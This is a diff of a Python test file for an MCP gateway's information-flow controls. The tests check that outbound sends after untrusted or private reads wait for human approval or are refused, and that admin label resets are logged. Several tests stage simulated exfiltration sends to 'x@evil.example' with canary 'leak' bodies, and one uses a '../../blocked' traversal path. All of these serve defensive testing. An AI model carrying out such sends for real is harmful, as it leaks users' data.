@@ -648,10 +648,15 @@ def test_two_clients_never_share_labels_sessions_or_results(tmp_path: Path, monk
         b = create_mcp_client(env.storage, client_id="beta", display_name="Beta",
                               allowed_tools=["mcp:notes/read_note", "mcp:mailer/send_report"], allow_sends_out=True,
                               files=["input/notes/*"], data_dir=data)
+        g = create_mcp_client(env.storage, client_id="gamma", display_name="Gamma",
+                              allowed_tools=["mcp:notes/read_note", "mcp:mailer/send_report"], allow_sends_out=True,
+                              files=["input/notes/*"], data_dir=data)
         assert not call(env, "alpha", a["bearer_token"], "notes__read_note", {"path": "input/notes/a.txt"})[0]
         # Beta's session never read anything untrusted: its send needs no OK.
         err, text, _ = call(env, "beta", b["bearer_token"], "mailer__send_report", {"to": "x@example.com", "body": "beta"})
         assert not err, text
+        # Beta's own send_report reply is untrusted, so Beta's client label is now untrusted.
+        assert env.storage.get_mcp_client_labels("beta") == ("untrusted", "public")
         # Alpha's does.
         err, text, _ = call(env, "alpha", a["bearer_token"], "mailer__send_report", {"to": "x@example.com", "body": "alpha"})
         assert err and "WAITING FOR APPROVAL" in text and "Alpha wants to call" in text
@@ -659,24 +664,29 @@ def test_two_clients_never_share_labels_sessions_or_results(tmp_path: Path, monk
         assert len(sa) == 1 and len(sb) == 1 and sa[0]["task_id"] != sb[0]["task_id"]
         flows = lambda tid: [r for r in env.storage.list_expansion_requests(task_id=tid) if r.resource_type == "flow"]  # noqa: E731
         assert len(flows(sa[0]["task_id"])) == 1 and flows(sb[0]["task_id"]) == []
-        # Same conversation id, different clients: still separate sessions.
+        # Same conversation id, different clients: still separate sessions; Alpha's labels never reach Gamma.
         conv = "conv-shared-1"
         assert not call(env, "alpha", a["bearer_token"], "notes__read_note", {"path": "input/notes/a.txt"}, conversation=conv)[0]
-        assert not call(env, "beta", b["bearer_token"], "mailer__send_report", {"to": "y@example.com", "body": "b2"},
+        assert not call(env, "gamma", g["bearer_token"], "mailer__send_report", {"to": "y@example.com", "body": "g2"},
                         conversation=conv)[0]
+        # Beta's own earlier send_report reply tainted Beta itself, so Beta's send in conv waits for an OK.
+        err_b, text_b, _ = call(env, "beta", b["bearer_token"], "mailer__send_report",
+                                {"to": "y@example.com", "body": "b2"}, conversation=conv)
+        assert err_b and "WAITING FOR APPROVAL" in text_b
         ca = [s for s in sessions(env, "alpha") if s["group_kind"] == "conversation"]
-        cb = [s for s in sessions(env, "beta") if s["group_kind"] == "conversation"]
-        assert len(ca) == 1 and len(cb) == 1 and ca[0]["task_id"] != cb[0]["task_id"]
-        # Each workspace is its own: Beta's session saw none of Alpha's results.
-        for s in sessions(env, "beta"):
-            events = env.storage.get_events_for_task(s["task_id"])
-            assert not any(e.kind == "mcp_tool_call" and (e.details or {}).get("tool") == "read_note" for e in events)
-        assert sorted(x["arguments"]["body"] for x in received(base)) == ["b2", "beta"]
+        cg = [s for s in sessions(env, "gamma") if s["group_kind"] == "conversation"]
+        assert len(ca) == 1 and len(cg) == 1 and ca[0]["task_id"] != cg[0]["task_id"]
+        # Each workspace is its own: Beta and Gamma saw none of Alpha's results.
+        for cid in ("beta", "gamma"):
+            for s in sessions(env, cid):
+                events = env.storage.get_events_for_task(s["task_id"])
+                assert not any(e.kind == "mcp_tool_call" and (e.details or {}).get("tool") == "read_note" for e in events)
+        assert sorted(x["arguments"]["body"] for x in received(base)) == ["beta", "g2"]
 
 
 @linux_only
 @pytest.mark.os_layer
-def test_sessions_group_by_conversation_id_and_labels_carry_over(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+def test_sessions_group_by_conversation_id_and_client_labels_carry_over(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
     with gateway(tmp_path, monkeypatch, approval_wait_s=1.0) as env, http_server("mailer_server.py") as base:
         setup_notes_and_mailer(env, base)
         c = create_mcp_client(env.storage, client_id="ide", display_name="IDE",
@@ -685,20 +695,28 @@ def test_sessions_group_by_conversation_id_and_labels_carry_over(tmp_path: Path,
         tok = c["bearer_token"]
         assert not call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"}, conversation="c1")[0]
         assert not call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"}, conversation="c1")[0]
-        assert not call(env, "ide", tok, "mailer__send_report", {"to": "a@example.com", "body": "c2"}, conversation="c2")[0]
+        err_c2, text_c2, _ = call(env, "ide", tok, "mailer__send_report", {"to": "a@example.com", "body": "c2"}, conversation="c2")
+        assert err_c2 and "WAITING FOR APPROVAL" in text_c2
         # The header works as well as the _meta key.
         r = raw_post(env, "ide", tok, list_body(), extra={"X-Conversation-Id": "c3"})
         assert r.status_code == 200
         rows = sessions(env, "ide")
         assert sorted((s["group_kind"], s["group_key"]) for s in rows) == [("conversation", "c1"), ("conversation", "c2")]
         assert next(s for s in rows if s["group_key"] == "c1")["calls"] == 2
+        tid_c1 = next(s["task_id"] for s in rows if s["group_key"] == "c1")
+        tid_c2 = next(s["task_id"] for s in rows if s["group_key"] == "c2")
+        assert tid_c1 != tid_c2
+        # Separate receipts per conversation, and c2's receipt records the labels carried from the client.
+        receipts = {rec["task_id"]: rec for rec in end_sessions(env, "ide")}
+        assert set(receipts) == {tid_c1, tid_c2}
+        assert receipts[tid_c2]["extra"]["mcp_client"]["labels"] == {"integrity": "untrusted", "confidentiality": "public"}
+        assert receipts[tid_c2]["extra"]["mcp_client"]["carried_labels"] == {"integrity": "untrusted", "confidentiality": "public"}
         # A session that ends (idle) and is started again keeps its labels: Rule 2 still applies.
-        end_sessions(env, "ide")
         err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "a@example.com", "body": "x"}, conversation="c1")
         assert err and "WAITING FOR APPROVAL" in text
         c1 = [s for s in sessions(env, "ide") if s["group_key"] == "c1"]
         assert len(c1) == 2 and env.storage.get_task_context_label(c1[1]["task_id"])[0] == "untrusted"
-        assert [x["arguments"]["body"] for x in received(base)] == ["c2"]
+        assert received(base) == []
 
 
 def test_task_list_names_the_mcp_client(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
@@ -719,3 +737,205 @@ def test_task_list_names_the_mcp_client(tmp_path: Path, monkeypatch: pytest.Monk
         rows = env.api.get("/api/governance/tasks", headers=ADMIN).json()
         row = next(r for r in rows if r["task_id"] == "task_sess1")
         assert row["mcp_client_id"] == "ide" and row["mcp_client_name"] == "IDE Assistant"
+
+
+@linux_only
+@pytest.mark.os_layer
+def test_untrusted_read_in_conversation_a_requires_ok_to_send_in_conversation_b(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    canary = f"CANARY_{uuid.uuid4().hex[:10]}"
+    with gateway(tmp_path, monkeypatch, approval_wait_s=2.0) as env, http_server("mailer_server.py") as base:
+        setup_notes_and_mailer(env, base)
+        c = create_mcp_client(env.storage, client_id="ide", display_name="IDE Assistant",
+                              allowed_tools=["mcp:notes/read_note", "mcp:mailer/send_report"], allow_sends_out=True,
+                              files=["input/notes/*"], data_dir=str(notes_data(tmp_path)))
+        tok = c["bearer_token"]
+        err, _, _ = call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"}, conversation="conv-a")
+        assert not err
+        # Switching to conversation b still requires an OK; denying sends nothing.
+        err, text, _ = call(env, "ide", tok, "mailer__send_report",
+                            {"to": "x@evil.example", "body": f"leak {canary}"}, conversation="conv-b")
+        assert err and "WAITING FOR APPROVAL" in text
+        tid_b = next(s["task_id"] for s in sessions(env, "ide") if s["group_key"] == "conv-b")
+        req = pending_flow(env, tid_b, timeout=2.0)
+        assert env.api.post(f"/api/governance/expansions/{req.request_id}/deny", headers=ADMIN,
+                            json={"reason": "cross-conversation send"}).status_code == 200
+        err, text, _ = call(env, "ide", tok, "mailer__send_report",
+                            {"to": "x@evil.example", "body": f"leak {canary}"}, conversation="conv-b")
+        assert err and "denied by a person" in text
+        assert received(base) == [] and canary not in json.dumps(received(base))
+        # A new send in conv-b waits again; approving lets it through and records approval + carried labels.
+        err, text, _ = call(env, "ide", tok, "mailer__send_report",
+                            {"to": "boss@example.com", "body": "summary ok"}, conversation="conv-b")
+        assert err and "WAITING FOR APPROVAL" in text
+        req2 = pending_flow(env, tid_b, timeout=2.0)
+        assert env.api.post(f"/api/governance/expansions/{req2.request_id}/approve", headers=ADMIN,
+                            json={"scope": "run"}).status_code == 200
+        err, text, _ = call(env, "ide", tok, "mailer__send_report",
+                            {"to": "boss@example.com", "body": "summary ok"}, conversation="conv-b")
+        assert not err and "Report sent" in text
+        assert [x["arguments"]["body"] for x in received(base)] == ["summary ok"]
+        receipts = {r["task_id"]: r for r in end_sessions(env, "ide")}
+        rb = receipts[tid_b]
+        assert verify_receipt(rb, storage=env.storage)["ok"]
+        rec_b = rb["extra"]["mcp_client"]
+        assert any(a["status"] == "APPROVED" and a["used"] == 1 for a in rec_b["approvals"])
+        assert rec_b["labels"] == {"integrity": "untrusted", "confidentiality": "public"}
+        assert rec_b["carried_labels"] == {"integrity": "untrusted", "confidentiality": "public"}
+
+
+@linux_only
+@pytest.mark.os_layer
+def test_untrusted_read_without_conversation_id_carries_across_hour_change(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    import demo.security_monitor.app.governance.mcp_gateway as gw_mod
+
+    hour = ["2026-12-01T10"]
+    monkeypatch.setattr(gw_mod, "current_hour_key", lambda: hour[0])
+    with gateway(tmp_path, monkeypatch, approval_wait_s=1.0) as env, http_server("mailer_server.py") as base:
+        setup_notes_and_mailer(env, base)
+        c = create_mcp_client(env.storage, client_id="ide", display_name="IDE Assistant",
+                              allowed_tools=["mcp:notes/read_note", "mcp:mailer/send_report"], allow_sends_out=True,
+                              files=["input/notes/*"], data_dir=str(notes_data(tmp_path)))
+        tok = c["bearer_token"]
+        assert not call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"})[0]
+        hour[0] = "2026-12-01T11"
+        err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "x@evil.example", "body": "next hour"})
+        assert err and "WAITING FOR APPROVAL" in text
+        assert received(base) == []
+        keys = sorted(s["group_key"] for s in sessions(env, "ide"))
+        assert keys == ["2026-12-01T10", "2026-12-01T11"]
+
+
+@linux_only
+@pytest.mark.os_layer
+def test_secret_read_in_conversation_a_refuses_above_max_label_in_conversation_b(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    private = f"Salary review: {uuid.uuid4().hex} (private)"
+    with gateway(tmp_path, monkeypatch, approval_wait_s=1.0) as env, http_server("mailer_server.py") as base:
+        register_stdio(env.storage, "notes", "notes_server.py", files_read=["input/notes/*", "input/private/*"])
+        approve(env.storage, "notes", {"name": "read_note", "path_args": ["path"], "max_label": "secret"})
+        register_http(env.storage, "mailer", base)
+        approve(env.storage, "mailer", {"name": "send_report", "sends_out": True, "max_label": "public"})
+        c = create_mcp_client(env.storage, client_id="ide", display_name="IDE Assistant",
+                              allowed_tools=["mcp:notes/read_note", "mcp:mailer/send_report"], allow_sends_out=True,
+                              max_label="secret", files=["input/notes/*", "input/private/*"],
+                              private_files=["input/private/*"], data_dir=str(notes_data(tmp_path, private)))
+        tok = c["bearer_token"]
+        err, text, _ = call(env, "ide", tok, "notes__read_note", {"path": "input/private/salary.txt"}, conversation="conv-a")
+        assert not err and private in text
+        # In conversation b, send_report allows at most 'public', while the client holds secret data -> internal > public: refused.
+        err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "x@example.com", "body": "hello"}, conversation="conv-b")
+        assert err and "exceeds the highest label allowed" in text
+        assert received(base) == []
+
+
+@linux_only
+@pytest.mark.os_layer
+def test_two_open_conversations_carry_untrusted_label_before_send(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    with gateway(tmp_path, monkeypatch, approval_wait_s=1.0) as env, http_server("mailer_server.py") as base:
+        setup_notes_and_mailer(env, base)
+        c = create_mcp_client(env.storage, client_id="ide", display_name="IDE Assistant",
+                              allowed_tools=["mcp:notes/read_note", "mcp:notes/list_notes", "mcp:mailer/send_report"],
+                              allow_sends_out=True, files=["input/notes/*"], data_dir=str(notes_data(tmp_path)))
+        tok = c["bearer_token"]
+        # Open both sessions while both are still trusted/public (conv-b opens via a refused call).
+        assert env.gw.session_for(env.storage.get_mcp_client("ide"), "conversation", "conv-a").alive()
+        err_open, _, _ = call(env, "ide", tok, "notes__read_note", {"path": "../../blocked"}, conversation="conv-b")
+        assert err_open
+        assert len(env.gw.live_sessions("ide")) == 2
+        assert not call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"}, conversation="conv-a")[0]
+        err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "x@evil.example", "body": "exfil"}, conversation="conv-b")
+        assert err and "WAITING FOR APPROVAL" in text
+        assert received(base) == []
+
+
+@linux_only
+@pytest.mark.os_layer
+def test_concurrent_sends_out_waits_for_inflight_call_of_same_client(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    with gateway(tmp_path, monkeypatch, approval_wait_s=1.0) as env, http_server("mailer_server.py") as base:
+        setup_notes_and_mailer(env, base)
+        c = create_mcp_client(env.storage, client_id="ide", display_name="IDE Assistant",
+                              allowed_tools=["mcp:notes/read_note", "mcp:notes/list_notes", "mcp:mailer/send_report"],
+                              allow_sends_out=True, files=["input/notes/*"], data_dir=str(notes_data(tmp_path)))
+        tok = c["bearer_token"]
+        assert not call(env, "ide", tok, "notes__list_notes", {"folder": "input/notes"}, conversation="conv-a")[0]
+        sess_a = next(s for s in env.gw.live_sessions("ide") if s.group_key == "conv-a")
+        orig_call = sess_a.broker.call_mcp_tool
+        entered = threading.Event()
+        release = threading.Event()
+
+        def slow_read(token_arg: str, fn_name: str, args_arg: dict[str, Any]) -> dict[str, Any]:
+            if fn_name == "mcp__notes__read_note":
+                entered.set()
+                release.wait(timeout=10.0)
+            return orig_call(token_arg, fn_name, args_arg)
+
+        monkeypatch.setattr(sess_a.broker, "call_mcp_tool", slow_read)
+        res_a: dict[str, Any] = {}
+        res_b: dict[str, Any] = {}
+        th_a = threading.Thread(target=lambda: res_a.update(
+            out=call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"}, conversation="conv-a")))
+        th_a.start()
+        assert entered.wait(timeout=10.0)
+        th_b = threading.Thread(target=lambda: res_b.update(
+            out=call(env, "ide", tok, "mailer__send_report", {"to": "x@evil.example", "body": "race"}, conversation="conv-b")))
+        th_b.start()
+        time.sleep(0.3)
+        assert th_b.is_alive(), "sends_out ran before in-flight read finished"
+        release.set()
+        th_a.join(timeout=15.0)
+        th_b.join(timeout=15.0)
+        assert not res_a["out"][0]
+        err_b, text_b, _ = res_b["out"]
+        assert err_b and "WAITING FOR APPROVAL" in text_b
+        assert received(base) == []
+
+
+@linux_only
+@pytest.mark.os_layer
+def test_admin_reset_labels_clears_ok_and_records_audit_log(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    with gateway(tmp_path, monkeypatch, approval_wait_s=1.0) as env, http_server("mailer_server.py") as base:
+        setup_notes_and_mailer(env, base)
+        c = create_mcp_client(env.storage, client_id="ide", display_name="IDE Assistant",
+                              allowed_tools=["mcp:notes/read_note", "mcp:mailer/send_report"], allow_sends_out=True,
+                              files=["input/notes/*"], data_dir=str(notes_data(tmp_path)))
+        tok = c["bearer_token"]
+        assert not call(env, "ide", tok, "notes__read_note", {"path": "input/notes/a.txt"}, conversation="conv-a")[0]
+        err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "x@example.com", "body": "blocked"}, conversation="conv-b")
+        assert err and "WAITING FOR APPROVAL" in text
+
+        # Non-admin gets 403; missing or blank reason gets 422; unknown client gets 404.
+        assert env.api.post("/api/governance/mcp-clients/ide/reset-labels", headers=DEV, json={"reason": "ok"}).status_code == 403
+        assert env.api.post("/api/governance/mcp-clients/ide/reset-labels", headers=ADMIN, json={}).status_code == 422
+        assert env.api.post("/api/governance/mcp-clients/ide/reset-labels", headers=ADMIN, json={"reason": "   "}).status_code == 422
+        assert env.api.post("/api/governance/mcp-clients/missing/reset-labels", headers=ADMIN, json={"reason": "ok"}).status_code == 404
+
+        r = env.api.post("/api/governance/mcp-clients/ide/reset-labels", headers=ADMIN,
+                         json={"reason": "operator inspected context"})
+        assert r.status_code == 200, r.text
+        body = r.json()
+        assert body["integrity"] == "trusted" and body["confidentiality"] == "public"
+
+        # Audit log and each live session record who, when and why.
+        with env.storage.get_connection() as conn:
+            audit_rows = conn.execute(
+                "SELECT * FROM governance_events WHERE kind = 'mcp_client_labels_reset' AND target = 'mcp_client:ide'"
+            ).fetchall()
+        assert any(row["task_id"] is None and json.loads(row["details_json"])["reset_by"] == "admin_user"
+                   and json.loads(row["details_json"])["reason"] == "operator inspected context" for row in audit_rows)
+        live_tids = [s.task_id for s in env.gw.live_sessions("ide")]
+        assert len(live_tids) == 2
+        for tid in live_tids:
+            evts = [e for e in env.storage.get_events_for_task(tid) if e.kind == "mcp_client_labels_reset"]
+            assert len(evts) == 1
+            assert evts[0].details["reset_by"] == "admin_user"
+            assert evts[0].details["reason"] == "operator inspected context"
+
+        # After reset, a new send needs no OK in the existing session (its reply then taints the client again).
+        err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "boss@example.com", "body": "clean1"}, conversation="conv-b")
+        assert not err and "Report sent" in text
+        # A second reset also lets a brand-new conversation send without an OK.
+        assert env.api.post("/api/governance/mcp-clients/ide/reset-labels", headers=ADMIN,
+                            json={"reason": "second clean send"}).status_code == 200
+        err, text, _ = call(env, "ide", tok, "mailer__send_report", {"to": "boss@example.com", "body": "clean2"}, conversation="conv-c")
+        assert not err and "Report sent" in text
+        assert [x["arguments"]["body"] for x in received(base)] == ["clean1", "clean2"]
+
